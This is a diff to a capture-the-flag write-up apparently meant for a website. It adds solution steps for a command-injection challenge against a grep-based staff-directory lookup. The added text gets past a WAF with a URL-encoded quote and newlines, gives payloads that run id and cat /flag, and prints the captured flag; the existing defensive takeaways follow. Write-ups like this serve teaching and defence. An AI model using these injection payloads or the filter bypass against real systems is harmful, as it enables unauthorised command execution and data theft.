@@ -27,5 +27,13 @@ heading = "Result"
 text = "The challenge response displayed the flag in the directory output, and the N0v4CTF checker accepted it for 100 points. The observed command output supported the injection finding rather than a simple search validation error."
 
 [[sections]]
+heading = "Solution steps"
+text = "1. Submit admin to the username lookup; it returns a directory record. Submitting a period returns multiple lines. Submitting -V prints GNU grep 3.11, identifying grep as the server-side lookup tool.\n\n2. The WAF blocks semicolon, pipe, command substitution, and backticks, but permits a single quote and an actual newline. In Burp Repeater, send this URL-encoded POST body: username=admin%27%0Aid%0A%23%27\n\n3. The response from id is uid=1000(ctfuser) gid=1000(ctfuser) groups=1000(ctfuser). Run ls -la / to confirm /flag exists and is readable.\n\n4. Replace id with cat /flag; the body is username=admin%27%0Acat%20%2Fflag%0A%23%27. The response contains NVR{_Cha113ng3_I1_3asy_}. The checker confirmed Correct! +100 points. No brute force was used."
+images = [
+  { src = "assets/writeups/n0v4ctf-2026/command-evidence-lookup-request.png", alt = "User lookup request containing the tested username input.", caption = "The input is sent through the username parameter of the lookup endpoint." },
+  { src = "assets/writeups/n0v4ctf-2026/command-evidence-command-result.png", alt = "Rendered result from the internal staff directory lookup.", caption = "The response confirms that the supplied input affected command execution." },
+]
+
+[[sections]]
 heading = "Defensive takeaways"
 text = "Use an application or database API for directory searches. If a separate process is necessary, call a fixed executable with separate arguments and avoid shell parsing. Restrict the web process's filesystem and system permissions."
